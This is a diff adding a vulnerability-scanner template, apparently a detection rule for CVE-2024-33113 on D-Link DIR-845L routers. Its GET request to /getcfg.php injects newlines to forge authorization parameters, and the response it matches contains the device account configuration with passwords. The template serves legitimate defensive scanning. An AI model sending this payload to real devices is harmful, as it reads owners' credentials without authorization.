@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-dlink-getcfg-info-leak
+CVEId: CVE-2024-33113
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/getcfg.php?a=%0A_POST_SERVICES=DEVICE.ACCOUNT%0AAUTHORIZED_GROUP=1'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 通过换行注入伪造 _POST_SERVICES 与 AUTHORIZED_GROUP，未授权读取设备账号配置
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      DEVICE.ACCOUNT
+      password>
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: '8.6'
+Fingerprint: D-Link
+Lang: []
+Tags: [info-leak]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: D-Link DIR-845L getcfg.php 未授权账号信息泄露（CVE-2024-33113）
+    Description: |
+      D-Link DIR-845L 路由器 /getcfg.php 的 a 参数值可被换行符 %0A 注入，伪造
+      _POST_SERVICES=DEVICE.ACCOUNT 与 AUTHORIZED_GROUP=1 两个内部参数，
+      绕过授权校验直接返回设备账号配置（含用户名与密码字段）。
+      判定依据（敏感字段回显）：只有响应同时包含服务名 DEVICE.ACCOUNT 与 password> XML 字段
+      才判定漏洞，正常首页/404 不会返回该结构，误报率低。
+      已知边界：仅覆盖受该注入影响的 D-Link 固件版本。
+    Solution: |
+      升级 D-Link 官方修复固件；对 getcfg.php 的参数做严格过滤，禁止换行注入。
+  en:
+    Name: D-Link DIR-845L getcfg.php Unauthenticated Account Disclosure (CVE-2024-33113)
+    Description: |
+      The a parameter of /getcfg.php on D-Link DIR-845L routers allows newline injection (%0A)
+      to forge the internal parameters _POST_SERVICES=DEVICE.ACCOUNT and AUTHORIZED_GROUP=1,
+      bypassing authorization and returning the device account configuration including passwords.
+      Detection (sensitive field echo): a hit requires both the DEVICE.ACCOUNT service name and the
+      password> XML field in the response, which normal pages never return.
+      Known limits: only affected D-Link firmware revisions are covered.
+    Solution: |
+      Apply the official D-Link firmware fix; strictly filter getcfg.php parameters to block newline
+      injection.
